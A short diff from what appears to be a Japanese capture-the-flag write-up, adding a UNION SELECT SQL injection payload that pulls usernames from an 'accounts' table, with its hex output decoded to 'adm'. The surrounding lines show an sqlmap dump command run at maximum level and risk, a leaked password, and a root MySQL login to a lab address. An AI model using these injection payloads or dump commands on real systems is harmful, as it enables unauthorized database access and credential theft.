@@ -123,6 +123,14 @@ sqlmap -r req.burp  --level 5 --risk 3 --batch --dump
 {
   "message": "HereIsYourPassWord1431"
 }
+
+
+587 UNION SELECT hex(substr(username,1,3)) FROM accounts
+{
+  "message": "61646D"
+}
+adm
+
 ### MySQLに繋いでみる。
 ```text
 $mysql -u root -h 10.129.182.210
